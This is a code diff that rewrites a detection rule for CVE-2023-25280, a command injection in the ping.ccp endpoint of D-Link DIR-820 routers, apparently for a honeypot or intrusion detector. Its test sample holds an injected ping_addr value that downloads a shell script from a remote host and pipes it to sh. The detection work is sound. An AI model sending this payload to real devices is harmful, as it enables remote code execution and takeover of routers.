@@ -1,33 +1,14 @@
-import re
-from request import Request
-from detection.rules.rule import Rule
-from detection.report import Report, Veredict
+from detection.rules.rule import Rule, Route, Extract, Sample
 
 
 class Cve_2023_25280(Rule):
 
-    title = "CVE-2023-25280"
-    exploit_ref = "CVE-2023-25280"
-    description = "CVE-2023-25280 remote command execution in DLINK devices"
-    port = 80
-    https = False
-    banner = None
-
-    def parse_request(self, request: Request) -> Report:
-
-        report = Report()
-        if request.request_type != 'POST':
-            return
-
-        # Exploit
-        if request.path != '/ping.ccp':
-            return
-
-        report.veredict = Veredict.EXPLOITATION
-
-        command_matches = re.findall(r'ping_addr=(.*?)(?:&|$)', request.post_body)
-        if command_matches:
-            cmd_match = command_matches[0]
-            report.command = cmd_match
-
-        return report
+    cve = "CVE-2023-25280"
+    description = "D-Link DIR-820 ping.ccp command injection"
+    tags = ('kev', 'iot', 'rce')
+    routes = (Route('POST', path='/ping.ccp', extract=Extract('form', 'ping_addr')),)
+    samples = (
+        Sample('POST', '/ping.ccp',
+               body='ccp_act=ping_v4&ping_addr=%24%28wget%20http%3A%2F%2F203.0.113.5%2Fd.sh%20-O-%7Csh%29',
+               command='$(wget http://203.0.113.5/d.sh -O-|sh)'),
+    )
